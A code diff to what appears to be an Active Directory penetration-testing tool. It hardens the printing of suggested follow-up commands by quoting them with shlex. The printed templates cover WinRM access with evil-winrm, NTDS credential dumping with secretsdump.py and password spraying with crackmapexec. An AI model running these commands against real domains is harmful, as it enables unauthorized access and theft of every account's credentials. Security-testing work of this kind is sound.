@@ -9,6 +9,7 @@ where the output files live, and which attack paths are available.
 
 import datetime
 import os
+import shlex
 
 from termcolor import colored
 
@@ -279,30 +280,42 @@ def generate_summary(
     if u and d:
         emit_quick_reference("\n  # Connect via WinRM", "white")
         if k:
-            emit_quick_reference(
-                f'  KRB5CCNAME={get_output_path(f"{u}.ccache")} evil-winrm -i {f} -r {d}',
-                "yellow",
-            )
+            cache = shlex.quote(get_output_path(f"{u}.ccache"))
+            command = shlex.join(["evil-winrm", "-i", f, "-r", d])
+            emit_quick_reference(f"  KRB5CCNAME={cache} {command}", "yellow")
         else:
-            emit_quick_reference(f"  evil-winrm -i {r} -u {u} -p '<password>'", "yellow")
+            command = shlex.join(["evil-winrm", "-i", r, "-u", u, "-p", "<password>"])
+            emit_quick_reference(f"  {command}", "yellow")
 
     if u:
         emit_quick_reference("\n  # Dump NTDS (if Domain Admin)", "white")
         if k:
-            emit_quick_reference(
-                f"  KRB5CCNAME={get_output_path(f'{u}.ccache')} secretsdump.py {d}/{u}@{f} -k -just-dc",
-                "yellow",
+            cache = shlex.quote(get_output_path(f"{u}.ccache"))
+            command = shlex.join(
+                ["secretsdump.py", f"{d}/{u}@{f}", "-k", "-just-dc"]
             )
+            emit_quick_reference(f"  KRB5CCNAME={cache} {command}", "yellow")
         else:
-            emit_quick_reference(f"  secretsdump.py {d}/{u}:'<password>'@{r} -just-dc", "yellow")
+            command = shlex.join(
+                ["secretsdump.py", f"{d}/{u}:<password>@{r}", "-just-dc"]
+            )
+            emit_quick_reference(f"  {command}", "yellow")
 
     if d:
         emit_quick_reference("\n  # Password spray (after cracking one account)", "white")
-        users_path = get_output_path("users.txt")
-        emit_quick_reference(
-            f"  crackmapexec smb {r} -u {users_path} -p '<cracked_password>' --continue-on-success",
-            "yellow",
+        command = shlex.join(
+            [
+                "crackmapexec",
+                "smb",
+                r,
+                "-u",
+                get_output_path("users.txt"),
+                "-p",
+                "<cracked_password>",
+                "--continue-on-success",
+            ]
         )
+        emit_quick_reference(f"  {command}", "yellow")
 
     emit_quick_reference("\n  # Start BloodHound CE (if installed)", "white")
     emit_quick_reference("  sudo bloodhound-ce", "yellow")
